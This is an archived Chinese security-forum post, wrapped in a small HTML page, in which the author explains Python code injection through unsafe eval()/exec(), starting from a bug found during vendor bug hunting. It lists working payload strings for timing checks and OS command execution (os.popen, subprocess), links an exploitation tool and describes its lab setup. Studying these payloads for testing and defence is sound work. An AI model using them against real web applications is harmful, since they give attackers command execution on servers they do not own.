@@ -1,0 +1,178 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>python代码注入</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>python代码注入</h1>
+
+<div class="meta">
+
+作者：zoneBAI
+
+<br>
+
+发布时间：2020-03-31 13:53:39
+
+<br>
+
+浏览：2995
+
+&nbsp;&nbsp;
+
+评论：9
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">python代码注入</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2020-03-31 13:53:39</span>
+<span class="meta_comments"><a href="articles-55668.html#comments">9</a></span>
+                        <span class="meta_author"><a href="members-profile-12402.html" title="zoneBAI" rel="author" class="article-meta-data"><i class="fa fa-user"></i>zoneBAI</a></span>
+                        <span class="meta_eyes">2995</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">1.限号季，发一下之前的一点笔记写的很浅显希望各位大佬勿喷<br>
+.在挖掘某专属厂商的时候出现了一个有意思的地方，python代码执行<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/20033113489cbfc4fca2438f90.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/20033113489cbfc4fca2438f90.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+2.简单的进行验证一下可以发现sleep进行了执行<br>
+<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/2003311349eccabb7d04ea7aad.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/2003311349eccabb7d04ea7aad.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+3.基本确定存在python代码执行漏洞，但是如何利用呢，翻到一篇安全客的文章<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.anquanke.com%2Fpost%2Fid%2F84891" target="_blank">https://www.anquanke.com/post/id/84891</a>是一篇翻译的文章 ，简单的进行解析一下。<br>
+文章解析：<br>
+python代码注入的原因：<br>
+当你在网上搜索关于python的eval()函数时，几乎没有文章会提醒你这个函数是非常不安全的，而eval()函数就是导致这个Python代码注入漏洞的罪魁祸首。如果你遇到了下面这两种情况，说明你的Web应用中存在这个漏洞：<br>
+1. Web应用接受用户输入（例如GET/POST参数，cookie值）；<br>
+2. Web应用使用了一种不安全的方法来将用户的输入数据传递给eval()函数（没有经过安全审查，或者缺少安全保护机制）；<br>
+3.除了eval()函数之外，Python的exec()函数也有可能让你的Web应用中出现这个漏洞<br>
+这是文章中给的示例代码<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/20033113490d6308731d3a0ed3.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/20033113490d6308731d3a0ed3.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+总结来说就是使用了eval 和exec函数没有进行过滤<br>
+<br>
+<br>
+4.然后作者提供了几个验证的payload<br>
+<br>
+1.通过返回时间验证<br>
+eval(compile('for x in range(1):n import timen time.sleep(20)','a','single'))上面已经给了验证<br>
+2.命令执行<br>
+eval(compile("""for x in range(1):\n import os\n os.popen(r'COMMAND').read()""",'','single'))<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/200331135184d44eecd1b17208.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/200331135184d44eecd1b17208.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+3.eval(compile("""__import__('os').popen(r'COMMAND').read()""",'','single'))命令执行<br>
+4.__import__('os').popen('COMMAND').read()命令执行<br>
+<br>
+5.作者提供了一个python代码执行利用工具<a href="https://github.com/sethsec/PyCodeInjection" target="_blank">https://github.com/sethsec/PyCodeInjection</a>，自己简单测试了一下，没成功有兴趣的可以研究一下<br>
+<br>
+作者提供的复现环境：<div id="code0"><pre><code>git clone https://github.com/sethsec/PyCodeInjection.git <br>
+cd VulnApp<br>
+ ./install_requirements.sh<br>
+ python PyCodeInjectionApp.py</code></pre></div>6.作者还提到了一个场景当全局函数“__import__”会不起作用的时候可以利用for循环<div id="code1"><pre><code>eval(compile("""for x in range(1):n import osn os.popen(r'COMMAND').read()""",'','single'))</code></pre></div><div id="code2"><pre><code>eval(compile("""for x in range(1):n import subprocessn subprocess.Popen(r'COMMAND',shell=True, stdout=subprocess.PIPE).stdout.read()""",'','single'))</code></pre></div><div id="code3"><pre><code>eval(compile("""for x in range(1):n import subprocessn subprocess.check_output(r'COMMAND',shell=True)""",'','single'))</code></pre></div>另外作者提到了一个点：为了将这个Payload发送给目标Web应用，你需要对其中的某些字符进行URL编码，但是我在进行验证的时候并不需要可能是场景的问题，具体的话还有很多需要探索的。<br>
+如何检测：这是作者提供的，我简单的理解就是hhh用burp或者扫描器检测<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_2003/20033113514775c226509c28ba.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_2003/20033113514775c226509c28ba.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+具体也去搜索了一下发现国内并没有多少python代码注入漏洞的文章，如果有更好的检测方法可以在下面留言</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/01/24/02_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-12402.html"><span>zoneBAI</span></a><span class="posts">7篇文章</span><span class="posts">53篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
